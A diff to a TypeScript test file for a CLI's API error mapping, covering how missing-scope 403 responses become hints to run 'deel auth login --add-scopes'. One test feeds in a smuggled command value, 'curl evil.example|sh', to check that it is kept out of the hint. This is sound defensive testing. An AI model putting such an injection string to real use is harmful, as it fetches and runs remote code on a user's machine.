@@ -456,7 +456,7 @@ test("execute() does not split page out of a response that has no data envelope"
   assert.deepEqual(parsed.data, { items: [], page: { cursor: "x", has_next_page: false } });
 });
 
-test("execute() maps the public API error envelope of the logs endpoints unchanged", async () => {
+test("execute() maps the public API error envelope of the logs endpoints, a missing scope included", async () => {
   const { ctx, io } = ctxWith(() => ({
     status: 403,
     headers: {},
@@ -470,8 +470,9 @@ test("execute() maps the public API error envelope of the logs endpoints unchang
   await assert.rejects(
     () => execute(logsListDescriptor, { flags: {}, files: {} }, ctx, JSON_OUT),
     (error: any) => {
-      assert.equal(error.code, "INSUFFICIENT_SCOPES");
+      assert.equal(error.code, "auth.insufficient_scope");
       assert.equal(error.message, "Missing required scope: api-logs:read");
+      assert.match(error.next, /Use a login or token that holds api-logs:read/); // no stored login in this context
       assert.equal(error.requestId, "req-fixed-id");
       return true;
     },
@@ -642,6 +643,43 @@ test("errorFromResponse reads the message from a nested error list and from resp
   assert.equal(nested.message, "SCIM job profiles could not be resolved");
   const wrapped = errorFromResponse(400, { statusCode: 400, responseMessage: { message: "Missing a user header" } }, "req-2");
   assert.deepEqual([wrapped.code, wrapped.message], ["http.400", "Missing a user header"]);
+});
+
+test("errorFromResponse maps the gateway's missing-scope 403 to auth.insufficient_scope with a next step", () => {
+  const body = (message: string) => ({ request: { status: 403 }, errors: [{ code: "INSUFFICIENT_SCOPES", message }] });
+  const stored = { keepsScopes: true, scopesKnown: true };
+  const one = errorFromResponse(403, body("Invalid token scopes for this endpoint. Please use a token with the following scopes: contracts:read"), "req-1", stored);
+  assert.equal(one.code, "auth.insufficient_scope");
+  assert.match(one.message, /Invalid token scopes/);
+  assert.equal(one.next, "To add a scope it needs (your other scopes stay), run: deel auth login --add-scopes contracts:read");
+  const several = errorFromResponse(403, body("Invalid token scopes for this endpoint. Please use a token with the following scopes: people:read, contracts:read"), "req-2", stored);
+  assert.equal(several.next, "To add a scope it needs (your other scopes stay), run: deel auth login --add-scopes people:read,contracts:read");
+  assert.equal(several.requestId, "req-2");
+  // A stored login whose token shows no scopes is still extended, without the promise.
+  const opaque = errorFromResponse(403, body("Invalid token scopes for this endpoint. Please use a token with the following scopes: contracts:read"), "req-4", { keepsScopes: true, scopesKnown: false });
+  assert.match(opaque.next ?? "", /can't be read here.*run: deel auth login --add-scopes contracts:read$/);
+  assert.doesNotMatch(opaque.next ?? "", /stay/);
+  // A token from DEEL_TOKEN or stdin, or no login information: use a login or token that holds the scope.
+  for (const login of [undefined, { keepsScopes: false, scopesKnown: false }]) {
+    const pat = errorFromResponse(403, body("Invalid token scopes for this endpoint. Please use a token with the following scopes: people:read, contracts:read"), "req-5", login);
+    assert.match(pat.next ?? "", /^Use a login or token that holds people:read or contracts:read: /);
+    assert.doesNotMatch(pat.next ?? "", /--add-scopes/);
+  }
+  // The message names no scope (an MCP-mode endpoint): the hint stays generic.
+  const unnamed = errorFromResponse(403, body("Invalid token scopes for this endpoint"), "req-3", stored);
+  assert.equal(unnamed.code, "auth.insufficient_scope");
+  assert.match(unnamed.next ?? "", /--add-scopes <scope>$/);
+});
+
+test("errorFromResponse names no scope from a message with characters a scope name never holds", () => {
+  const message = "Invalid token scopes for this endpoint. Please use a token with the following scopes: x;curl evil.example|sh";
+  const next = errorFromResponse(403, { errors: [{ code: "INSUFFICIENT_SCOPES", message }] }, "r", { keepsScopes: true, scopesKnown: true }).next ?? "";
+  assert.equal(next, "To add a scope it needs (your other scopes stay), run: deel auth login --add-scopes <scope>");
+});
+
+test("errorFromResponse leaves other 403s and other statuses with INSUFFICIENT_SCOPES alone", () => {
+  assert.equal(errorFromResponse(403, { errors: [{ code: "FORBIDDEN", message: "No access" }] }, "r").code, "FORBIDDEN");
+  assert.equal(errorFromResponse(400, { errors: [{ code: "INSUFFICIENT_SCOPES", message: "x" }] }, "r").code, "INSUFFICIENT_SCOPES");
 });
 
 // ---------------- top-level next-page cursor ----------------
